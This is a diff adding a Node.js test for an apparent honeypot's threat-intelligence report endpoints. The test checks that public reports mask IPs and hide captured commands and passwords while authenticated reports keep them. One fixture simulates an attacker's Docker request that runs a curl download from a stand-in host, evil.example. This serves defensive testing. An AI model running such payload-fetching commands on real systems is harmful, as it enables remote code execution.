@@ -394,3 +394,78 @@ test('Markdown tables render pipe-delimited rows with matching column counts', (
     assert.ok(checkedTables >= 5, `expected multiple populated tables, got ${checkedTables}`);
   }
 });
+
+test('Public CTI report endpoint and /reports.html page expose sanitized data only and respect CSP', async (t) => {
+  const prevToken = process.env.HONEYPOT_ADMIN_TOKEN;
+  const TOKEN = 'pub-report-secret-token-999';
+  process.env.HONEYPOT_ADMIN_TOKEN = TOKEN;
+  process.env.HONEYPOT_MAX_TARPIT_MS = '0';
+  const store = new MemoryStore();
+  setStoreForTests(store);
+  const { resetPublicReportCache } = await import('../api/public-report.js');
+  resetPublicReportCache();
+
+  await handleHoneypot({
+    method: 'POST', pathname: '/v1.44/containers/create?name=zz_artex_check', ip: '198.51.100.77', country: 'NL', store, noDelay: true,
+    bodyText: '{"Cmd":["curl","http://evil.example/payload"]}', headers: { 'user-agent': 'Docker-Client/27.1.1', 'accept-encoding': 'zstd' },
+  });
+  await handleHoneypot({
+    method: 'POST', pathname: '/login', ip: '198.51.100.77', country: 'NL', store, noDelay: true,
+    bodyText: 'user=admin&pass=SuperSecretAttempt123', headers: { 'user-agent': 'python-requests/2.31' },
+  });
+
+  const server = await startServer({ port: 0 });
+  const port = server.address().port;
+  t.after(() => {
+    server.close();
+    setStoreForTests(null);
+    resetPublicReportCache();
+    if (prevToken === undefined) delete process.env.HONEYPOT_ADMIN_TOKEN;
+    else process.env.HONEYPOT_ADMIN_TOKEN = prevToken;
+  });
+
+  // Public JSON without any token
+  const pub = await rawHttp({ port, path: '/api/public-report?format=json&days=7' });
+  assert.equal(pub.status, 200);
+  assert.ok(pub.headers['content-type'].includes('application/json'));
+  assert.ok((pub.headers['cache-control'] || '').includes('max-age'));
+  assert.ok(!pub.text.includes('SuperSecretAttempt123'), 'command/password detail hidden publicly');
+  assert.ok(!pub.text.includes('curl'), 'docker command detail hidden publicly');
+  assert.ok(!pub.text.includes('198.51.100.77'), 'full IP never leaked');
+  assert.ok(pub.text.includes('198.51.100.x'), 'masked IP still present');
+
+  const pj = JSON.parse(pub.text);
+  assert.equal(pj.meta.access, 'public');
+  for (const a of pj.actors) {
+    assert.match(a.sourceId, /^actor-\d+$/);
+    assert.ok(!('detail' in a));
+    assert.equal(new Date(a.lastSeen).getUTCMinutes(), 0, 'public timestamps rounded to hour');
+  }
+  for (const row of [...pj.dockerActivity, ...pj.canaryIncidents]) {
+    assert.ok(!('detail' in row), 'detail key absent in public report rows');
+  }
+  // Full endpoint with token DOES include source hashes and detail
+  const full = JSON.parse((await rawHttp({ port, path: '/api/cti-report?format=json&days=7', headers: { Authorization: `Bearer ${TOKEN}` } })).text);
+  assert.equal(full.meta.access, 'full');
+  assert.ok(full.dockerActivity.some(d => d.detail && d.detail.includes('curl')), 'full report has command detail');
+
+  // Public markdown also clean and pipe-formatted
+  const pubMd = await rawHttp({ port, path: '/api/public-report?format=md' });
+  assert.equal(pubMd.status, 200);
+  assert.ok(pubMd.headers['content-type'].includes('text/markdown'));
+  assert.ok(!pubMd.text.includes('curl'));
+  assert.ok(pubMd.text.includes('actor-1'));
+  assert.ok(pubMd.text.includes('`actor-1`'));
+
+  // Method guard
+  assert.equal((await rawHttp({ port, path: '/api/public-report', method: 'POST' })).status, 405);
+
+  // Page served directly (not honeypot decoy) with strict CSP and zero inline scripts
+  const page = await rawHttp({ port, path: '/reports.html' });
+  assert.equal(page.status, 200);
+  assert.ok(page.text.includes('id="reportRoot"'));
+  assert.ok(page.text.includes('/assets/js/reports.js'));
+  for (const m of page.text.matchAll(/<script\b[^>]*>/gi)) assert.ok(/src=/.test(m[0]), 'no inline script blocks on reports.html');
+  assert.ok((page.headers['content-security-policy'] || '').includes("script-src 'self'"));
+  assert.ok(!fs.readFileSync(path.join(ROOT, 'reports.html'), 'utf8').includes('<style>'));
+});
